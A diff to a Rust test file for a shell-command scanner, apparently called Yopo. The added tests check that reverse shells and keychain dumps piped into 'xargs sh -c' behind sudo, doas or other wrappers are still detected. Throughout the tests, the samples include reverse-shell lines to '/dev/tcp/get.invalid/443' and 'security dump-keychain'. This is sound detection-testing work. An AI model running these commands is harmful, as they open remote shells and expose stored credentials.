@@ -4529,15 +4529,13 @@ fn text_that_echo_or_printf_hands_to_a_shell_is_read() {
         assert!(has(&report, "reverse-shell"), "{sample:?}");
     }
     // A word that a run takes after its first one is a parameter of the code.
-    // And what `xargs` is handed behind `sudo` is not followed, with or
-    // without `-n`.
+    // What `xargs` is handed behind `sudo` is read as it is here: see
+    // `text_that_xargs_is_handed_behind_sudo_is_read`.
     for sample in [
         "echo 'true bash</dev/tcp/get.invalid/443' | xargs sh -c",
         "echo 'true bash</dev/tcp/get.invalid/443' | xargs -L1 sh -c",
         "echo 'true bash</dev/tcp/get.invalid/443' | xargs -n2 sh -c",
         "echo 'true bash</dev/tcp/get.invalid/443' | xargs -n1 -L1 sh -c",
-        "echo 'true bash</dev/tcp/get.invalid/443' | sudo xargs -n1 sh -c",
-        "echo 'bash</dev/tcp/get.invalid/443' | sudo xargs sh -c",
     ] {
         let report = check(sample);
         assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
@@ -4636,6 +4634,148 @@ fn long_texts_that_echo_and_printf_hand_to_a_shell_are_read_quickly() {
         assert!(
             elapsed < std::time::Duration::from_millis(1500),
             "printed text took {elapsed:?}"
+        );
+    }
+}
+
+#[test]
+fn text_that_xargs_is_handed_behind_sudo_is_read() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    let ids = |report: &yopo_rs::Report| {
+        let mut ids: Vec<_> = report.findings.iter().map(|f| f.id).collect();
+        ids.retain(|id| *id != "sudo");
+        ids.sort_unstable();
+        ids.dedup();
+        ids
+    };
+    let reverse = "bash</dev/tcp/get.invalid/443";
+    // A wrapper in front of `xargs` leaves what `xargs` does with the text:
+    // the shell behind it takes the first word of each run as its code.
+    for (wrapped, plain) in [
+        ("sudo xargs sh -c", "xargs sh -c"),
+        ("sudo -u root xargs sh -c", "xargs sh -c"),
+        ("sudo -E xargs bash -c", "xargs bash -c"),
+        ("doas xargs sh -c", "xargs sh -c"),
+        ("env X=1 xargs sh -c", "xargs sh -c"),
+        ("nohup xargs sh -c", "xargs sh -c"),
+        ("command xargs sh -c", "xargs sh -c"),
+        ("exec xargs sh -c", "xargs sh -c"),
+        ("sudo timeout 5 xargs sh -c", "timeout 5 xargs sh -c"),
+        ("timeout 5 sudo xargs sh -c", "timeout 5 xargs sh -c"),
+        ("sudo xargs sudo sh -c", "xargs sudo sh -c"),
+        ("sudo xargs -0 sh -c", "xargs -0 sh -c"),
+        ("sudo xargs -I{} sh -c '{}'", "xargs -I{} sh -c '{}'"),
+    ] {
+        let (wrapped, plain) = (
+            format!("echo '{reverse}' | {wrapped}"),
+            format!("echo '{reverse}' | {plain}"),
+        );
+        let report = check(&wrapped);
+        assert_eq!(report.code(), 11, "{wrapped:?}: {report:?}");
+        assert!(has(&report, "reverse-shell"), "{wrapped:?}");
+        assert!(has(&report, "pipe-shell"), "{wrapped:?}");
+        assert_eq!(ids(&report), ids(&check(&plain)), "{wrapped:?}");
+    }
+    // `-n` and `-L` start a run for every so many words or lines there too.
+    for sample in [
+        format!("echo 'true {reverse}' | sudo xargs -n1 sh -c"),
+        format!("echo true '{reverse}' | sudo xargs -n 1 sh -c"),
+        format!("printf 'true\\n{reverse}\\n' | sudo xargs -L1 sh -c"),
+        format!("echo 'true x {reverse} y' | doas xargs -n2 sh -c"),
+    ] {
+        let report = check(&sample);
+        assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+        assert!(has(&report, "reverse-shell"), "{sample:?}");
+    }
+    for sample in [
+        "echo security dump-keychain | sudo xargs -0 sh -c",
+        "printf 'true\\nsecurity dump-keychain\\n' | sudo xargs -I{} sh -c '{}'",
+        "cat <<'EOF' | sudo xargs -0 sh -c\nsecurity dump-keychain\nEOF",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+        assert!(has(&report, "keychain-access"), "{sample:?}");
+    }
+    // Harmless text, and a word that a run takes as a parameter, read as
+    // they do with no wrapper in front: the shell is reported and no more.
+    for (wrapped, plain) in [
+        ("echo 'ls' | sudo xargs sh -c", "echo 'ls' | xargs sh -c"),
+        ("echo hello | sudo xargs sh -c", "echo hello | xargs sh -c"),
+        (
+            "echo 'true ls' | sudo xargs -n1 sh -c",
+            "echo 'true ls' | xargs -n1 sh -c",
+        ),
+        (
+            "echo 'true bash</dev/tcp/get.invalid/443' | sudo xargs sh -c",
+            "echo 'true bash</dev/tcp/get.invalid/443' | xargs sh -c",
+        ),
+        (
+            "echo 'true bash</dev/tcp/get.invalid/443' | sudo xargs -n2 sh -c",
+            "echo 'true bash</dev/tcp/get.invalid/443' | xargs -n2 sh -c",
+        ),
+        (
+            "cat notes.txt | sudo xargs sh -c",
+            "cat notes.txt | xargs sh -c",
+        ),
+    ] {
+        let report = check(wrapped);
+        assert_eq!(report.code(), 10, "{wrapped:?}: {report:?}");
+        assert!(!has(&report, "reverse-shell"), "{wrapped:?}");
+        assert!(has(&report, "pipe-shell"), "{wrapped:?}");
+        assert_eq!(ids(&report), ids(&check(plain)), "{wrapped:?}");
+    }
+    // The text is not followed, and the line is never clean: an option of
+    // `sudo` that Yopo does not know, and a shell that is given no `-c`,
+    // which any shell after `sudo` still stands for.
+    for sample in [
+        "echo 'bash</dev/tcp/get.invalid/443' | sudo --frobnicate xargs sh -c",
+        "echo 'bash</dev/tcp/get.invalid/443' | sudo xargs sh",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
+        assert!(!has(&report, "reverse-shell"), "{sample:?}");
+    }
+    // Code that is written out is the code, and the text is a parameter.
+    let report = check("echo x | sudo xargs sh -c 'security dump-keychain'");
+    assert_eq!(report.code(), 11, "{report:?}");
+    let report = check("echo 'bash</dev/tcp/get.invalid/443' | sudo xargs sh -c 'echo hi'");
+    assert_eq!(report.code(), 10, "{report:?}");
+    assert!(!has(&report, "reverse-shell"), "{report:?}");
+}
+
+#[test]
+fn long_texts_handed_to_xargs_behind_sudo_are_read_quickly() {
+    // The words in front of the shell are read once more, word by word, for
+    // each shell behind `xargs`.
+    for input in [
+        format!(
+            "echo {}'bash</dev/tcp/get.invalid/443' | sudo xargs -n1 sh -c",
+            "true ".repeat(8_000)
+        ),
+        format!(
+            "printf '{}bash</dev/tcp/get.invalid/443\\n' | doas xargs -L1 sh -c",
+            "true\\n".repeat(8_000)
+        ),
+        "echo 'bash</dev/tcp/get.invalid/443' | sudo xargs sh -c\n".repeat(1_500),
+        // Many options of the wrapper and of `xargs` in front of the shell.
+        format!(
+            "echo 'bash</dev/tcp/get.invalid/443' | sudo {}xargs {}sh -c",
+            "-E ".repeat(4_000),
+            "-t ".repeat(4_000)
+        ),
+    ] {
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!(
+            "{} bytes handed to xargs behind sudo, {elapsed:?}",
+            input.len()
+        );
+        assert_eq!(report.code(), 11, "{} bytes", input.len());
+        assert!(report.findings.iter().any(|f| f.id == "reverse-shell"));
+        assert!(
+            elapsed < std::time::Duration::from_millis(1500),
+            "text behind sudo xargs took {elapsed:?}"
         );
     }
 }
